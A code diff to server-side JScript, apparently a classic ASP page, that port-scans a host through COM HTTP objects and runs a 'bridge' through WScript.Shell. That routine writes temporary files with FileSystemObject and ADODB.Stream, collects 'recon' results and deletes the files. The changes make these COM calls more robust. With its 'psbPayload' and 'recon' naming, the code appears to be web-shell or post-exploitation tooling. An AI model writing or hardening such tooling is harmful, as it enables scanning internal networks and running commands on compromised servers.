@@ -41,7 +41,7 @@ var progId = "", backend = "";
 var progs = [["WinHttp.WinHttpRequest.5.1", "winhttp"], ["MSXML2.ServerXMLHTTP.6.0", "xmlhttp"], ["MSXML2.ServerXMLHTTP", "xmlhttp"]];
 for (i = 0; i < progs.length; i++) {
     try {
-        if (typeof Server !== "undefined" && Server.CreateObject) {
+        if (typeof Server !== "undefined" && Server && typeof Server.CreateObject !== "undefined") {
             var testObj = Server.CreateObject(progs[i][0]);
             if (testObj) { progId = progs[i][0]; backend = progs[i][1]; break; }
         }
@@ -69,9 +69,9 @@ while (idx < ports.length && new Date().getTime() < hardDeadline) {
         var url = "http://" + host + ":" + port + "/";
         try {
             var req = Server.CreateObject(progId);
-            if (typeof req.SetTimeouts === "function") req.SetTimeouts(timeoutMs, timeoutMs, ioTimeout, ioTimeout);
-            else if (typeof req.setTimeouts === "function") req.setTimeouts(timeoutMs, timeoutMs, ioTimeout, ioTimeout);
-            if (typeof req.Open === "function") { req.Open("HEAD", url, true); req.Send(); }
+            if (typeof req.SetTimeouts !== "undefined") req.SetTimeouts(timeoutMs, timeoutMs, ioTimeout, ioTimeout);
+            else if (typeof req.setTimeouts !== "undefined") req.setTimeouts(timeoutMs, timeoutMs, ioTimeout, ioTimeout);
+            if (typeof req.Open !== "undefined") { req.Open("HEAD", url, true); req.Send(); }
             else { req.open("HEAD", url, true); req.send(); }
             batch.push({ req: req, port: port, done: false, exp: new Date().getTime() + timeoutMs });
         } catch (se) {
@@ -88,8 +88,8 @@ while (idx < ports.length && new Date().getTime() < hardDeadline) {
             if (item.done) continue;
             try {
                 var ready = false;
-                if (typeof item.req.WaitForResponse === "function") ready = !!item.req.WaitForResponse(0);
-                else if (typeof item.req.waitForResponse === "function") ready = !!item.req.waitForResponse(0);
+                if (typeof item.req.WaitForResponse !== "undefined") ready = !!item.req.WaitForResponse(0);
+                else if (typeof item.req.waitForResponse !== "undefined") ready = !!item.req.waitForResponse(0);
                 else ready = (item.req.readyState === 4);
                 if (ready) {
                     var st = 0;
@@ -98,7 +98,7 @@ while (idx < ports.length && new Date().getTime() < hardDeadline) {
                     item.done = true; pending--; checked++;
                 } else if (now >= item.exp) {
                     try { if (typeof item.req.readyState === "number" && item.req.readyState >= 2) open.push(item.port); } catch (ig2) {}
-                    try { if (typeof item.req.Abort === "function") item.req.Abort(); else if (typeof item.req.abort === "function") item.req.abort(); } catch (ig3) {}
+                    try { if (typeof item.req.Abort !== "undefined") item.req.Abort(); else if (typeof item.req.abort !== "undefined") item.req.abort(); } catch (ig3) {}
                     item.done = true; pending--; checked++;
                 }
             } catch (we) {
@@ -109,7 +109,7 @@ while (idx < ports.length && new Date().getTime() < hardDeadline) {
     }
     for (i = 0; i < batch.length; i++) {
         if (!batch[i].done) {
-            try { if (typeof batch[i].req.Abort === "function") batch[i].req.Abort(); else if (typeof batch[i].req.abort === "function") batch[i].req.abort(); } catch (ig4) {}
+            try { if (typeof batch[i].req.Abort !== "undefined") batch[i].req.Abort(); else if (typeof batch[i].req.abort !== "undefined") batch[i].req.abort(); } catch (ig4) {}
         }
     }
 }
@@ -134,7 +134,7 @@ function psbJsStr(s) {
     return o + "\"";
 }
 function psbCom(name) {
-    try { if (typeof Server !== "undefined" && Server.CreateObject) return Server.CreateObject(name); } catch (e1) {}
+    try { if (typeof Server !== "undefined" && Server && typeof Server.CreateObject !== "undefined") return Server.CreateObject(name); } catch (e1) {}
     try { if (typeof ActiveXObject !== "undefined") return new ActiveXObject(name); } catch (e2) {}
     return null;
 }
@@ -256,7 +256,7 @@ function psbPayload() {
 function psbCallBridge(bridgeAction, argsText) {
     var sh = psbCom("WScript.Shell");
     var fso = psbCom("Scripting.FileSystemObject");
-    if (!sh || typeof sh.Run !== "function" || !fso) return { ok: false, code: "com_unavailable", message: "WScript.Shell or Scripting.FileSystemObject unavailable" };
+    if (!sh || typeof sh.Run === "undefined" || !fso) return { ok: false, code: "com_unavailable", message: "WScript.Shell or Scripting.FileSystemObject unavailable" };
     if (!psbCom("ADODB.Stream")) return { ok: false, code: "com_unavailable", message: "ADODB.Stream unavailable" };
     var tmp = "";
     try { tmp = "" + fso.GetSpecialFolder(2); } catch (eTmp) { return { ok: false, code: "com_unavailable", message: "temp directory unavailable" }; }
@@ -285,7 +285,7 @@ function psbCallBridge(bridgeAction, argsText) {
         if (map["ok"] === "1") return { ok: true, map: map };
         return { ok: false, code: map["error_code"] || "recon_failed", message: map["error_message"] || "bridge failed" };
     } catch (eRun) {
-        try { if (fso && fso.DeleteFile) { try { fso.DeleteFile(inPath, true); } catch (x1) {} try { fso.DeleteFile(csPath, true); } catch (x2) {} try { fso.DeleteFile(outPath, true); } catch (x3) {} } } catch (ig) {}
+        try { if (fso && typeof fso.DeleteFile !== "undefined") { try { fso.DeleteFile(inPath, true); } catch (x1) {} try { fso.DeleteFile(csPath, true); } catch (x2) {} try { fso.DeleteFile(outPath, true); } catch (x3) {} } } catch (ig) {}
         return { ok: false, code: "com_unavailable", message: psbFirstLine(eRun && eRun.message ? eRun.message : eRun) };
     }
 }
